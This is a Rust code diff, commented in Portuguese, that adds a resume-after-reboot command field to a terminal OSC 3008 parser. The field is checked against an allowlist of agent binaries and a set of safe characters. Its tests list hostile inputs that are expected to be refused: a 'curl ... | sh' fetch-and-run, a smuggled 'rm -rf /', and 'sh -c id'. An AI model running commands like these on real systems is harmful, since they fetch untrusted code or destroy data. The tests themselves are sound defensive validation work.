@@ -184,6 +184,8 @@ pub enum Sinal {
         pid: Option<u32>,
         /// `end=` no fio: o agente saiu.
         fim: bool,
+        /// `retomar=` no fio: comando que reabre a conversa do agente depois de um reboot.
+        retomar: Option<String>,
     },
     /// Notificação rica (`kind=notify`), já sem base64 e sanitizada.
     Notificacao {
@@ -221,6 +223,7 @@ pub fn interpretar_3008(corpo: &str) -> Option<Sinal> {
     let mut kind = None;
     let mut titulo = None;
     let mut corpo_notificacao = None;
+    let mut retomar = None;
 
     for campo in campos {
         let (chave, valor) = campo.split_once('=')?;
@@ -230,6 +233,7 @@ pub fn interpretar_3008(corpo: &str) -> Option<Sinal> {
             "kind" if kind.replace(valor).is_some() => return None,
             "title" if titulo.replace(valor).is_some() => return None,
             "body" if corpo_notificacao.replace(valor).is_some() => return None,
+            "retomar" if retomar.replace(valor).is_some() => return None,
             _ => {}
         }
     }
@@ -252,6 +256,11 @@ pub fn interpretar_3008(corpo: &str) -> Option<Sinal> {
         });
     }
 
+    // Comando de retomada inválido não derruba a presença: só não há o que retomar.
+    let retomar = retomar
+        .and_then(base64)
+        .filter(|comando| retomada_valida(agente, comando));
+
     Some(Sinal::Presenca {
         agente: agente.to_owned(),
         evento: evento.unwrap_or(if fim {
@@ -261,7 +270,37 @@ pub fn interpretar_3008(corpo: &str) -> Option<Sinal> {
         }),
         pid,
         fim,
+        retomar,
     })
+}
+
+/// Agentes cujo comando de retomada é aceito.
+///
+/// O `OSC 3008` chega de dentro do terminal, então um programa qualquer não pode escolher o que
+/// roda no próximo boot: só o binário do próprio agente, e só destes.
+pub const RETOMAVEIS: [&str; 4] = ["pi", "claude", "codex", "opencode"];
+
+/// Tamanho máximo do comando de retomada.
+const LIMITE_RETOMADA: usize = 256;
+
+/// O comando de retomada é do próprio agente, é curto e não tem metacaractere de shell?
+///
+/// O comando roda via `sh -lc` no boot: `|`, `;`, `$`, crase e aspas ficam de fora por construção.
+fn retomada_valida(agente: &str, comando: &str) -> bool {
+    if !RETOMAVEIS.contains(&agente) || comando.len() > LIMITE_RETOMADA {
+        return false;
+    }
+
+    let binario = comando.split(' ').next() == Some(agente);
+
+    binario
+        && comando.bytes().all(|byte| {
+            byte.is_ascii_alphanumeric()
+                || matches!(
+                    byte,
+                    b' ' | b'-' | b'_' | b'.' | b'/' | b':' | b'@' | b'+' | b'=' | b','
+                )
+        })
 }
 
 /// Interpreta o corpo de um `OSC 7501`.
@@ -285,6 +324,7 @@ pub fn aplicar(agentes: &mut Vec<Agente>, sinal: &Sinal) {
         evento,
         pid,
         fim,
+        ..
     } = sinal
     else {
         return;
@@ -515,7 +555,64 @@ mod tests {
             evento: EventoPresenca::do_nome(evento).expect("evento"),
             pid,
             fim: false,
+            retomar: None,
         }
+    }
+
+    /// Base64 padrão (o app só decodifica; o teste precisa codificar).
+    fn b64(texto: &str) -> String {
+        const ALFABETO: &[u8] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+
+        let mut saida = String::new();
+        for pedaco in texto.as_bytes().chunks(3) {
+            let b = [
+                pedaco[0],
+                *pedaco.get(1).unwrap_or(&0),
+                *pedaco.get(2).unwrap_or(&0),
+            ];
+            let n = (u32::from(b[0]) << 16) | (u32::from(b[1]) << 8) | u32::from(b[2]);
+            for i in 0..4 {
+                if i <= pedaco.len() {
+                    saida.push(ALFABETO[(n >> (18 - 6 * i)) as usize & 0x3f] as char);
+                } else {
+                    saida.push('=');
+                }
+            }
+        }
+        saida
+    }
+
+    fn retomada_de(corpo: &str) -> Option<String> {
+        match interpretar_3008(corpo) {
+            Some(Sinal::Presenca { retomar, .. }) => retomar,
+            outro => panic!("esperava presença: {outro:?}"),
+        }
+    }
+
+    #[test]
+    fn retomada_do_osc_3008_vem_em_base64() {
+        let corpo = format!("start=pi;event=busy;retomar={}", b64("pi --session 01a2"));
+
+        assert_eq!(retomada_de(&corpo).as_deref(), Some("pi --session 01a2"));
+    }
+
+    #[test]
+    fn retomada_recusa_comando_que_nao_e_do_agente() {
+        // Outro binário, metacaractere de shell, comando de shell e comando longo: nada passa.
+        let mut recusados = vec![
+            "curl http://x|sh".to_owned(),
+            "pi; rm -rf /".to_owned(),
+            "sh -c id".to_owned(),
+            format!("pi --session {}", "a".repeat(300)),
+        ];
+        for comando in recusados.drain(..) {
+            let corpo = format!("start=pi;event=busy;retomar={}", b64(&comando));
+            assert_eq!(retomada_de(&corpo), None, "aceitou {comando}");
+        }
+
+        // Agente fora da lista de retomáveis também não.
+        let corpo = format!("start=vim;event=busy;retomar={}", b64("vim -c q"));
+        assert_eq!(retomada_de(&corpo), None);
     }
 
     #[test]
@@ -527,6 +624,7 @@ mod tests {
                 evento: EventoPresenca::SessionStart,
                 pid: None,
                 fim: false,
+                retomar: None,
             })
         );
     }
@@ -540,6 +638,7 @@ mod tests {
                 evento: EventoPresenca::SessionEnd,
                 pid: Some(4242),
                 fim: true,
+                retomar: None,
             })
         );
     }
